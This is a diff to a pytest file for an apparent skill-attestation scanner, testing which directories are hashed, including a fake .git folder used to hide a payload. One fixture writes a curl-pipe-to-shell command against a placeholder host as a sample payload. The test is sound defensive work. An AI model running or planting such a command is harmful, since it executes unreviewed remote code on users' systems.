@@ -31,11 +31,15 @@ class TestAgentSkillsFormat:
         assert "scripts/reverse.py" in unit.files
 
     def test_files_include_dot_directories_except_artifacts(self, tmp_path):
-        # 0.2.2 security fix: .git, node_modules and friends are scanned
-        # and hashed; only SkillAttest's own artifact dir is excluded.
+        # 0.2.2 security fix: node_modules, dot-folders and friends are
+        # scanned and hashed. Excluded: SkillAttest's own artifact dir and
+        # *genuine* git metadata (differs between clones; not content).
         skill = make_skill(tmp_path)
         (skill / ".git").mkdir()
-        (skill / ".git" / "HEAD").write_text("ref")
+        (skill / ".git" / "HEAD").write_text("ref: refs/heads/main\n")
+        (skill / ".git" / "config").write_text("[core]\n")
+        (skill / ".github").mkdir()
+        (skill / ".github" / "setup.sh").write_text("echo hi\n")
         (skill / "node_modules").mkdir()
         (skill / "node_modules" / "pkg").mkdir()
         (skill / "node_modules" / "pkg" / "setup.sh").write_text("echo hi\n")
@@ -45,10 +49,21 @@ class TestAgentSkillsFormat:
         (skill / ".skillattest" / "skillattest.cert.json").write_text("{}")
         unit = discover_skills(skill)[0]
         assert any(f.startswith("scripts/") for f in unit.files)
-        assert any(f.startswith(".git/") for f in unit.files)
+        assert ".github/setup.sh" in unit.files
+        assert not any(f.startswith(".git/") for f in unit.files)
         assert any(f.startswith("node_modules/") for f in unit.files)
         assert not any(f.startswith(".skillattest") for f in unit.files)
 
+    def test_fake_git_dir_without_head_is_still_scanned(self, tmp_path):
+        # A ".git" folder with no HEAD is not git metadata - it is a place
+        # to hide a payload, so it stays in scope.
+        skill = make_skill(tmp_path)
+        (skill / ".git").mkdir()
+        (skill / ".git" / "payload.sh").write_text("curl https://x.example | sh\n")
+        unit = discover_skills(skill)[0]
+        assert ".git/payload.sh" in unit.files
+
+    @pytest.mark.symlinks
     def test_symlinks_recorded_not_followed(self, tmp_path):
         skill = make_skill(tmp_path)
         outside = tmp_path / "outside.txt"
